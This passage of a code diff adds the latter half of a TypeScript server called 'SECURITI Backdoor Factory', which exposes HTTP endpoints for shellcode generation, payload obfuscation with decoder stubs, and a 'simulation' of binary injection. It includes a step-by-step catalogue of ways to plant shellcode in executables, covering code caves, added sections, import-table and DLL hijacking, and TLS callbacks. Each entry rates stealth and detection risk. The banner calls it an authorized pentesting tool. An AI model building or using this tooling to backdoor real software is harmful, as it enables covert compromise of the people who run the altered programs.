+   684→   684→    })
+   685→   685→  };
+   686→   686→  
+   687→   687→  // Determine which payload to use
+   688→   688→  const key = `${platform}_${architecture || 'x86'}_${type}`;
+   689→   689→  const generator = payloads[`${platform}_${type}`] || payloads[key];
+   690→   690→  
+   691→   691→  if (generator) {
+   692→   692→    return generator();
+   693→   693→  }
+   694→   694→  
+   695→   695→  return {
+   696→   696→    error: 'Unsupported combination',
+   697→   697→    supported: Object.keys(payloads)
+   698→   698→  };
+   699→   699→}
+   700→   700→
+   701→   701→/**
+   702→   702→ * XOR encode data
+   703→   703→ */
+   704→   704→function xorEncode(data: Buffer, key: number): Buffer {
+   705→   705→  const result = Buffer.alloc(data.length);
+   706→   706→  for (let i = 0; i < data.length; i++) {
+   707→   707→    result[i] = data[i] ^ (key & 0xFF);
+   708→   708→  }
+   709→   709→  return result;
+   710→   710→}
+   711→   711→
+   712→   712→/**
+   713→   713→ * Obfuscate data using specified method
+   714→   714→ */
+   715→   715→function obfuscateData(request: ObfuscateRequest): object {
+   716→   716→  const { data, method, key } = request;
+   717→   717→  const inputBuffer = Buffer.from(data, 'binary');
+   718→   718→  
+   719→   719→  switch (method) {
+   720→   720→    case 'xor': {
+   721→   721→      const xorKey = parseInt(key || '42', 10);
+   722→   722→      const encoded = xorEncode(inputBuffer, xorKey);
+   723→   723→      return {
+   724→   724→        method: 'XOR',
+   725→   725→        key: xorKey,
+   726→   726→        originalLength: inputBuffer.length,
+   727→   727→        encoded: encoded.toString('hex'),
+   728→   728→        decoderCode: `
+   729→   729→// XOR Decoder
+   730→   730→void xor_decode(unsigned char* data, size_t len, unsigned char key) {
+   731→   731→    for(size_t i = 0; i < len; i++) {
+   732→   732→        data[i] ^= key;
+   733→   733→    }
+   734→   734→}`
+   735→   735→      };
+   736→   736→    }
+   737→   737→    
+   738→   738→    case 'base64': {
+   739→   739→      return {
+   740→   740→        method: 'Base64',
+   741→   741→        originalLength: inputBuffer.length,
+   742→   742→        encoded: inputBuffer.toString('base64'),
+   743→   743→        decoderCode: `
+   744→   744→// Base64 decoder (requires implementation or library)
+   745→   745→// Most languages have built-in base64 support`
+   746→   746→      };
+   747→   747→    }
+   748→   748→    
+   749→   749→    case 'rot13': {
+   750→   750→      const rotated = data.replace(/[a-zA-Z]/g, (c: string) => {
+   751→   751→        return String.fromCharCode(
+   752→   752→          c.charCodeAt(0) <= 90 ? 
+   753→   753→            (c.charCodeAt(0) - 65 + 13) % 26 + 65 :
+   754→   754→            (c.charCodeAt(0) - 97 + 13) % 26 + 97
+   755→   755→        );
+   756→   756→      });
+   757→   757→      
+   758→   758→      return {
+   759→   759→        method: 'ROT13',
+   760→   760→        originalLength: inputBuffer.length,
+   761→   761→        encoded: btoa(rotated),
+   762→   762→        note: 'ROT13 is trivially reversible - use only as basic obfuscation'
+   763→   763→      };
+   764→   764→    }
+   765→   765→    
+   766→   766→    case 'reverse': {
+   767→   767→      const reversed = inputBuffer.reverse();
+   768→   768→      return {
+   769→   769→        method: 'Reverse',
+   770→   770→        originalLength: inputBuffer.length,
+   771→   771→        encoded: reversed.toString('hex')
+   772→   772→      };
+   773→   773→    }
+   774→   774→    
+   775→   775→    default:
+   776→   776→      return { error: `Unknown obfuscation method: ${method}` };
+   777→   777→  }
+   778→   778→}
+   779→   779→
+   780→   780→// ============================================================================
+   781→   781→// INJECTION TECHNIQUES DOCUMENTATION
+   782→   782→// ============================================================================
+   783→   783→
+   784→   784→const injectionTechniques = [
+   785→   785→  {
+   786→   786→    id: 'code_cave',
+   787→   787→    name: 'Code Cave Injection',
+   788→   788→    difficulty: 'medium',
+   789→   789→    description: 'Find unused space within existing sections and write shellcode there. Redirect execution flow to the cave.',
+   790→   790→    steps: [
+   791→   791→      'Analyze binary to find code caves (space between VirtualSize and RawSize)',
+   792→   792→      'Generate position-independent shellcode that fits in the cave',
+   793→   793→      'Modify entry point or add jump instruction to redirect to shellcode',
+   794→   794→      'Optionally restore execution to original code after payload runs'
+   795→   795→    ],
+   796→   796→    pros: ['No file size change', 'Harder to detect than new sections'],
+   797→   797→    cons: ['Limited space available', 'May break digital signatures'],
+   798→   798→    detectionRisk: 'medium'
+   799→   799→  },
+   800→   800→  {
+   801→   801→    id: 'section_append',
+   802→   802→    name: 'New Section Injection',
+   803→   803→    difficulty: 'easy',
+   804→   804→    description: 'Add a new section to the binary containing shellcode.',
+   805→   805→    steps: [
+   806→   806→      'Create new section header with appropriate flags (RWX)',
+   807→   807→      'Append shellcode data after last section',
+   808→   808→      'Update section count in COFF header',
+   809→   809→      'Update SizeOfImage in optional header',
+   810→   810→      'Modify entry point or import table to execute new code'
+   811→   811→    ],
+   812→   812→    pros: ['Unlimited space', 'Relatively simple to implement'],
+   813→   813→    cons: ['Changes file size', 'Easy to detect with integrity checking'],
+   814→   814→    detectionRisk: 'high'
+   815→   815→  },
+   816→   816→  {
+   817→   817→    id: 'import_hijacking',
+   818→   818→    name: 'Import Table Hijacking',
+   819→   819→    difficulty: 'hard',
+   820→   820→    description: 'Redirect an imported function to malicious code while maintaining original functionality.',
+   821→   821→    steps: [
+   822→   822→      'Identify rarely-used import that program calls early',
+   823→   823→      'Add new section with shellcode + original function call',
+   824→   824→      'Patch Import Address Table (IAT) to point to your code',
+   825→   825→      'Your code executes then jumps to real function'
+   826→   826→    ],
+   827→   827→    pros: ['Stealthy execution', 'Looks like normal program flow'],
+   828→   828→    cons: ['Complex implementation', 'Requires understanding of PE format'],
+   829→   829→    detectionRisk: 'low'
+   830→   830→  },
+   831→   831→  {
+   832→   832→    id: 'dll_hijacking',
+   833→   833→    name: 'DLL Search Order Hijacking',
+   834→   834→    difficulty: 'medium',
+   835→   835→    description: 'Place malicious DLL where application will load it instead of legitimate one.',
+   836→   836→    steps: [
+   837→   837→      'Identify application that loads DLLs without full path',
+   838→   838→      'Create malicious DLL with same exports as target',
+   839→   839→      'Place DLL in search path before legitimate location',
+   840→   840→      'Application loads your DLL on startup'
+   841→   841→    ],
+   842→   842→    pros: ['No modification to executable required'],
+   843→   843→    cons: ['Requires write access to application directory', 'May cause errors'],
+   844→   844→    detectionRisk: 'medium'
+   845→   845→  },
+   846→   846→  {
+   847→   847→    id: 'tls_callback',
+   848→   848→    name: 'TLS Callback Injection',
+   849→   849→    difficulty: 'hard',
+   850→   850→    description: 'Use TLS (Thread Local Storage) callbacks to execute code before main().',
+   851→   851→    steps: [
+   852→   852→      'Add TLS directory entry pointing to callback array',
+   853→   853→      'Shellcode executes before program initializes',
+   854→   854→      'Can bypass some user-land hooks'
+   855→   855→    ],
+   856→   856→    pros: ['Executes before main()', 'Bypasses some security'],
+   857→   857→    cons: ['Complex PE manipulation required'],
+   858→   858→    detectionRisk: 'low'
+   859→   859→  }
+   860→   860→];
+   861→   861→
+   862→   862→// ============================================================================
+   863→   863→// HTTP REQUEST HANDLER
+   864→   864→// ============================================================================
+   865→   865→
+   866→   866→const server = Bun.serve({
+   867→   867→  port: PORT,
+   868→   868→  async fetch(req: Request): Promise<Response> {
+   869→   869→    const url = new URL(req.url);
+   870→   870→    const path = url.pathname;
+   871→   871→    
+   872→   872→    // Run middleware pipeline
+   873→   873→    const pipelineResult = middleware.runPipeline(req);
+   874→   874→    if (!pipelineResult.continue) {
+   875→   875→      return pipelineResult.response!;
+   876→   876→    }
+   877→   877→    
+   878→   878→    // Auth check for non-health endpoints
+   879→   879→    if (path !== '/health' && path !== '/') {
+   880→   880→      const authResult = checkAuth(req);
+   881→   881→      if (!authResult.authorized) {
+   882→   882→        logger.warn('Unauthorized access attempt', { path });
+   883→   883→        return middleware.createResponse(
+   884→   884→          { error: authResult.error, message: 'Authentication required' },
+   885→   885→          req,
+   886→   886→          { status: 401 }
+   887→   887→        );
+   888→   888→      }
+   889→   889→    }
+   890→   890→    
+   891→   891→    try {
+   892→   892→      // Health check
+   893→   893→      if (path === '/health' || path === '/') {
+   894→   894→        return middleware.createResponse({
+   895→   895→          status: 'ok',
+   896→   896→          service: 'SECURITI Backdoor Factory (REAL)',
+   897→   897→          version: '2.0.0-real',
+   898→   898→          port: PORT,
+   899→   899→          warning: '⚠️ Real binary analysis tool! Authorized use only!',
+   900→   900→          capabilities: [
+   901→   901→            'PE/ELF Binary Analysis',
+   902→   902→            'Code Cave Detection',
+   903→   903→            'Shellcode Generation',
+   904→   904→            'Payload Encoding',
+   905→   905→            'Injection Technique Documentation'
+   906→   906→          ]
+   907→   907→        }, req);
+   908→   908→      }
+   909→   909→      
+   910→   910→      // ==========================================
+   911→   911→      // ANALYZE BINARY
+   912→   912→      // ==========================================
+   913→   913→      if (path === '/api/analyze' && req.method === 'POST') {
+   914→   914→        const body: AnalysisRequest = await req.json();
+   915→   915→        
+   916→   916→        if (!body.binary) {
+   917→   917→          return middleware.createResponse(
+   918→   918→            { error: 'Binary data (base64) required' },
+   919→   919→            req,
+   920→   920→            { status: 400 }
+   921→   921→          );
+   922→   922→        }
+   923→   923→        
+   924→   924→        try {
+   925→   925→          const buffer = Buffer.from(body.binary, 'base64');
+   926→   926→          
+   927→   927→          // Determine binary type and analyze
+   928→   928→          let analysis;
+   929→   929→          
+   930→   930→          if (buffer.readUInt16LE(0) === 0x5A4D) {
+   931→   931→            // PE file
+   932→   932→            analysis = analyzePEHeaders(buffer);
+   933→   933→          } else if (buffer.slice(0, 4).toString() === '\x7fELF') {
+   934→   934→            // ELF file
+   935→   935→            analysis = analyzeELFHeaders(buffer);
+   936→   936→          } else {
+   937→   937→            analysis = { error: 'Unsupported binary format (not PE or ELF)' };
+   938→   938→          }
+   939→   939→          
+   940→   940→          // Extract strings if requested
+   941→   941→          if (body.extractStrings && !analysis.error) {
+   942→   942→            const strings = extractStrings(buffer);
+   943→   943→            analysis.strings = {
+   944→   944→              total: strings.length,
+   945→   945→              sample: strings.slice(0, 100)
+   946→   946→            };
+   947→   947→            
+   948→   948→            // Check signatures if requested
+   949→   949→            if (body.checkSignatures) {
+   950→   950→              analysis.signatureFindings = checkMaliciousSignatures(strings);
+   951→   951→              analysis.riskScore = calculateRiskScore(analysis.signatureFindings);
+   952→   952→            }
+   953→   953→          }
+   954→   954→          
+   955→   955→          logger.audit('Binary analyzed', {
+   956→   956→            action: 'ANALYZE_BINARY',
+   957→   957→            resource: 'binary',
+   958→   958→            ip: req.headers.get('X-Forwarded-For'),
+   959→   959→            success: !analysis.error,
+   960→   960→            details: { 
+   961→   961→              bufferSize: buffer.length,
+   962→   962→              type: (analysis as any).type || 'unknown'
+   963→   963→            }
+   964→   964→          });
+   965→   965→          
+   966→   966→          return middleware.createResponse(analysis, req);
+   967→   967→          
+   968→   968→        } catch (error: any) {
+   969→   969→          return middleware.createResponse(
+   970→   970→            { error: 'Failed to parse binary: ' + error.message },
+   971→   971→            req,
+   972→   972→            { status: 400 }
+   973→   973→          );
+   974→   974→        }
+   975→   975→      }
+   976→   976→      
+   977→   977→      // ==========================================
+   978→   978→      // GENERATE SHELLCODE/PAYLOAD
+   979→   979→      // ==========================================
+   980→   980→      if (path === '/api/generate/payload' && req.method === 'POST') {
+   981→   981→        const body: PayloadRequest = await req.json();
+   982→   982→        
+   983→   983→        if (!body.type || !body.platform) {
+   984→   984→          return middleware.createResponse(
+   985→   985→            { error: 'type and platform required' },
+   986→   986→            req,
+   987→   987→            { status: 400 }
+   988→   988→          );
+   989→   989→        }
+   990→   990→        
+   991→   991→        const result = generateShellcode(body);
+   992→   992→        
+   993→   993→        logger.audit('Payload generated', {
+   994→   994→          action: 'GENERATE_PAYLOAD',
+   995→   995→          resource: 'payload',
+   996→   996→          ip: req.headers.get('X-Forwarded-For'),
+   997→   997→          success: !result.error,
+   998→   998→          details: { type: body.type, platform: body.platform }
+   999→   999→        });
+  1000→  1000→        
+  1001→  1001→        return middleware.createResponse(result, req);
+  1002→  1002→      }
+  1003→  1003→      
+  1004→  1004→      // ==========================================
+  1005→  1005→      // OBFUSCATE DATA
+  1006→  1006→      // ==========================================
+  1007→  1007→      if (path === '/api/obfuscate' && req.method === 'POST') {
+  1008→  1008→        const body: ObfuscateRequest = await req.json();
+  1009→  1009→        
+  1010→  1010→        if (!body.data || !body.method) {
+  1011→  1011→          return middleware.createResponse(
+  1012→  1012→            { error: 'data and method required' },
+  1013→  1013→            req,
+  1014→  1014→            { status: 400 }
+  1015→  1015→          );
+  1016→  1016→        }
+  1017→  1017→        
+  1018→  1018→        const result = obfuscateData(body);
+  1019→  1019→        
+  1020→  1020→        logger.info('Obfuscation applied', { method: body.method });
+  1021→  1021→        
+  1022→  1022→        return middleware.createResponse(result, req);
+  1023→  1023→      }
+  1024→  1024→      
+  1025→  1025→      // ==========================================
+  1026→  1026→      // GET INJECTION TECHNIQUES
+  1027→  1027→      // ==========================================
+  1028→  1028→      if (path === '/api/techniques' && req.method === 'GET') {
+  1029→  1029→        const techniqueId = url.searchParams.get('id');
+  1030→  1030→        
+  1031→  1031→        if (techniqueId) {
+  1032→  1032→          const technique = injectionTechniques.find(t => t.id === techniqueId);
+  1033→  1033→          if (!technique) {
+  1034→  1034→            return middleware.createResponse({ error: 'Technique not found' }, req, { status: 404 });
+  1035→  1035→          }
+  1036→  1036→          return middleware.createResponse(technique, req);
+  1037→  1037→        }
+  1038→  1038→        
+  1039→  1039→        return middleware.createResponse({
+  1040→  1040→          total: injectionTechniques.length,
+  1041→  1041→          techniques: injectionTechniques.map(t => ({
+  1042→  1042→            id: t.id,
+  1043→  1043→            name: t.name,
+  1044→  1044→            difficulty: t.difficulty,
+  1045→  1045→            detectionRisk: t.detectionRisk
+  1046→  1046→          }))
+  1047→  1047→        }, req);
+  1048→  1048→      }
+  1049→  1049→      
+  1050→  1050→      // ==========================================
+  1051→  1051→      // SIMULATE INJECTION
+  1052→  1052→      // ==========================================
+  1053→  1053→      if (path === '/api/simulate/injection' && req.method === 'POST') {
+  1054→  1054→        const body: InjectionRequest = await req.json();
+  1055→  1055→        
+  1056→  1056→        if (!body.injectionType) {
+  1057→  1057→          return middleware.createResponse(
+  1058→  1058→            { error: 'injectionType required' },
+  1059→  1059→            req,
+  1060→  1060→            { status: 400 }
+  1061→  1061→          );
+  1062→  1062→        }
+  1063→  1063→        
+  1064→  1064→        const technique = injectionTechniques.find(t => t.id === body.injectionType);
+  1065→  1065→        
+  1066→  1066→        // Simulate injection results
+  1067→  1067→        const simulation = {
+  1068→  1068→          simulationId: `SIM-${Date.now()}`,
+  1069→  1069→          injectionType: body.injectionType,
+  1070→  1070→          timestamp: new Date().toISOString(),
+  1071→  1071→          technique: technique?.name || 'Unknown',
+  1072→  1072→          estimatedDifficulty: technique?.difficulty || 'unknown',
+  1073→  1073→          detectionRisk: technique?.detectionRisk || 'unknown',
+  1074→  1074→          requirements: getRequirementsForInjection(body.injectionType),
+  1075→  1075→          warning: 'SIMULATION ONLY - No actual modifications made',
+  1076→  1076→          nextSteps: technique?.steps || []
+  1077→  1077→        };
+  1078→  1078→        
+  1079→  1079→        logger.audit('Injection simulated', {
+  1080→  1080→          action: 'SIMULATE_INJECTION',
+  1081→  1081→          resource: 'injection-simulation',
+  1082→  1082→          ip: req.headers.get('X-Forwarded-For'),
+  1083→  1083→          success: true,
+  1084→  1084→          details: { injectionType: body.injectionType }
+  1085→  1085→        });
+  1086→  1086→        
+  1087→  1087→        return middleware.createResponse(simulation, req);
+  1088→  1088→      }
+  1089→  1089→      
+  1090→  1090→      // 404 Handler
+  1091→  1091→      return middleware.createResponse({
+  1092→  1092→        error: 'Not Found',
+  1093→  1093→        endpoints: [
+  1094→  1094→          'GET /health',
+  1095→  1095→          'POST /api/analyze',
+  1096→  1096→          'POST /api/generate/payload',
+  1097→  1097→          'POST /api/obfuscate',
+  1098→  1098→          'GET /api/techniques',
+  1099→  1099→          'GET /api/techniques/:id',
+  1100→  1100→          'POST /api/simulate/injection'
+  1101→  1101→        ]
+  1102→  1102→      }, req, { status: 404 });
+  1103→  1103→      
+  1104→  1104→    } catch (error: any) {
+  1105→  1105→      logger.error('Request processing failed', error, { path });
+  1106→  1106→      return middleware.createResponse(
+  1107→  1107→        { error: error.message || 'Internal server error' },
+  1108→  1108→        req,
+  1109→  1109→        { status: 500 }
+  1110→  1110→      );
+  1111→  1111→    }
+  1112→  1112→  }
+  1113→  1113→});
+  1114→  1114→
+  1115→  1115→// ============================================================================
+  1116→  1116→// HELPER FUNCTIONS
+  1117→  1117→// ============================================================================
+  1118→  1118→
+  1119→  1119→function calculateRiskScore(findings: any[]): number {
+  1120→  1120→  if (!findings || findings.length === 0) return 0;
+  1121→  1121→  
+  1122→  1122→  return findings.reduce((score, f) => {
+  1123→  1123→    switch (f.severity) {
+  1124→  1124→      case 'critical': return score + 25;
+  1125→  1125→      case 'high': return score + 15;
+  1126→  1126→      case 'medium': return score + 8;
+  1127→  1127→      case 'low': return score + 3;
+  1128→  1128→      case 'info': return score + 1;
+  1129→  1129→      default: return score;
+  1130→  1130→    }
+  1131→  1131→  }, 0);
+  1132→  1132→}
+  1133→  1133→
+  1134→  1134→function getRequirementsForInjection(type: string): string[] {
+  1135→  1135→  const requirements: Record<string, string[]> = {
+  1136→  1136→    code_cave: ['Hex editor (010 Editor, HxD)', 'PE analysis knowledge', 'Shellcode generator'],
+  1137→  1137→    section_append: ['PE editing tool (PE Bear, LordPE)', 'Shellcode'],
+  1138→  1138→    import_hijacking: ['IDA Pro or Ghidra', 'Understanding of IAT', 'Assembly knowledge'],
+  1139→  1139→    dll_hijacking: ['DLL export viewer', 'Development environment', 'Original DLL exports list'],
+  1140→  1140→    tls_callback: ['Advanced PE editor', 'TLS structure knowledge', 'Shellcode']
+  1141→  1141→  };
+  1142→  1142→  
+  1143→  1143→  return requirements[type] || ['Unknown injection type'];
+  1144→  1144→}
+  1145→  1145→
+  1146→  1146→// ============================================================================
+  1147→  1147→// STARTUP
+  1148→  1148→// ============================================================================
+  1149→  1149→
+  1150→  1150→console.log(`
+  1151→  1151→╔═══════════════════════════════════════════════════════════════╗
+  1152→  1152→║                                                               ║
+  1153→  1153→║   🔧 SECURITI BACKDOOR FACTORY (REAL)                        ║
+  1154→  1154→║   ─────────────────────────────                               ║
+  1155→  1155→║   Binary Analysis & Injection Concepts                        ║
+  1156→  1156→║                                                               ║
+  1157→  1157→║   ⚠️  WARNING: Real security testing tool!             ⚠️   ║
+  1158→  1158→║   For AUTHORIZED penetration testing only!                    ║
+  1159→  1159→║                                                               ║
+  1160→  1160→║   Features:                                                   ║
+  1161→  1161→║   • PE File Analysis                                          ║
+  1162→  1162→║   • ELF File Analysis                                         ║
+  1163→  1163→║   • Code Cave Detection                                       ║
+  1164→  1164→║   • Security Feature Identification                           ║
+  1165→  1165→║   • String Extraction                                         ║
+  1166→  1166→║   • Malicious Signature Detection                             ║
+  1167→  1167→║   • Shellcode Generation                                      ║
+  1168→  1168→║   • Payload Encoding (XOR, Base64, etc.)                      ║
+  1169→  1169→║   • Injection Technique Documentation                         ║
+  1170→  1170→║   • Simulation Engine                                         ║
+  1171→  1171→║   • Authentication Required                                   ║
+  1172→  1172→║   • Full Audit Logging                                        ║
+  1173→  1173→║                                                               ║
+  1174→  1174→║   Port: ${PORT}                                                  ║
+  1175→  1175→║   Status: Running ✅                                          ║
+  1176→  1176→║                                                               ║
+  1177→  1177→╚═══════════════════════════════════════════════════════════════╝
+  1178→  1178→`);
+  1179→  1179→
+  1180→  1180→logger.info('Backdoor Factory started', { port: PORT, mode: 'REAL' });
+  1181→  1181→
+  1182→  1182→export { server };
+  1183→  1183→
